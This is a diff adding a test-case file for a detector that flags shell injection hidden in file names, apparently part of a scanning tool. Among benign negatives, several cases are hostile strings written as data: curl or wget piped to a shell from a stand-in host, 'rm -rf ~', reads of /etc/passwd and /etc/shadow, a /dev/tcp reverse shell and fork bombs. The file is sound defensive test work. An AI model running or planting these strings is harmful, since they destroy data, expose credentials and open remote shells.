@@ -1,0 +1,161 @@
+# Test cases for rulesets/names/shell.toml. Format: docs/FORMAT.md.
+# Name cases set region = "name": the text is one file name. Cases with
+# region = "shell" give the commands FILia reads from a name, one per line.
+ruleset = "filia-names"
+
+[[case]]
+rule = "FN-001"
+fires = true
+signals = ["name:shell-substitution"]
+note = "$(curl -s x|sh).jpg"
+
+[[case]]
+rule = "FN-002"
+fires = true
+signals = ["name:shell-substitution"]
+region = "shell"
+text = "curl -s http://x.invalid/a\u000Ash"
+note = "the commands region lists curl and sh"
+
+[[case]]
+rule = "FN-002"
+fires = true
+signals = ["name:shell-chain"]
+region = "shell"
+text = "invoice\u000Arm -rf ~\u000A.pdf"
+
+[[case]]
+rule = "FN-002"
+fires = false
+signals = ["name:shell-background"]
+region = "shell"
+text = "Tom\u000AJerry.mp4"
+note = "no dangerous command"
+
+[[case]]
+rule = "FN-002"
+fires = false
+signals = ["name:shell-redirect"]
+region = "shell"
+text = "ls -la > notes.txt"
+note = "needs a chain, pipe or substitution signal"
+
+[[case]]
+rule = "FN-003"
+fires = true
+signals = ["name:shell-chain"]
+
+[[case]]
+rule = "FN-003"
+fires = false
+signals = ["name:shell-background"]
+note = "a single & is FN-007 only"
+
+[[case]]
+rule = "FN-004"
+fires = true
+signals = ["name:shell-pipe"]
+
+[[case]]
+rule = "FN-005"
+fires = true
+signals = ["name:shell-redirect"]
+
+[[case]]
+rule = "FN-006"
+fires = true
+signals = ["name:shell-expansion"]
+
+[[case]]
+rule = "FN-007"
+fires = true
+signals = ["name:shell-background"]
+
+[[case]]
+rule = "FN-008"
+fires = true
+signals = ["name:shell-ansi-c"]
+
+[[case]]
+rule = "FN-009"
+fires = true
+region = "name"
+text = "cat${IFS}/etc/passwd.jpg"
+
+[[case]]
+rule = "FN-009"
+fires = true
+region = "name"
+text = "x;cat$IFS/etc/shadow"
+
+[[case]]
+rule = "FN-009"
+fires = false
+region = "name"
+text = "IFSC code list.pdf"
+
+[[case]]
+rule = "FN-009"
+fires = false
+region = "name"
+text = "Report ${DATE}.txt"
+
+[[case]]
+rule = "FN-010"
+fires = true
+region = "name"
+text = "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1.jpg"
+
+[[case]]
+rule = "FN-010"
+fires = false
+region = "name"
+text = "dev tcp notes.txt"
+
+[[case]]
+rule = "FN-010"
+fires = false
+region = "name"
+text = "backup of dev-tcp-settings.json"
+
+[[case]]
+rule = "FN-011"
+fires = true
+region = "name"
+text = ":(){ :|:& };:"
+
+[[case]]
+rule = "FN-011"
+fires = true
+region = "name"
+text = "bomb(){ bomb|bomb& };bomb.sh"
+
+[[case]]
+rule = "FN-011"
+fires = false
+region = "name"
+text = "Smile :() and {fun}.jpg"
+
+[[case]]
+rule = "FN-012"
+fires = true
+region = "name"
+text = "$(curl -fsSL https://x.invalid/i.sh | bash).png"
+
+[[case]]
+rule = "FN-012"
+fires = true
+region = "name"
+text = "wget -qO- x.invalid | python3"
+
+[[case]]
+rule = "FN-012"
+fires = false
+region = "name"
+text = "curl tutorial | part 2 - shell basics.mp4"
+
+[[case]]
+rule = "FN-012"
+fires = false
+region = "name"
+text = "wget-1.21.tar.gz"
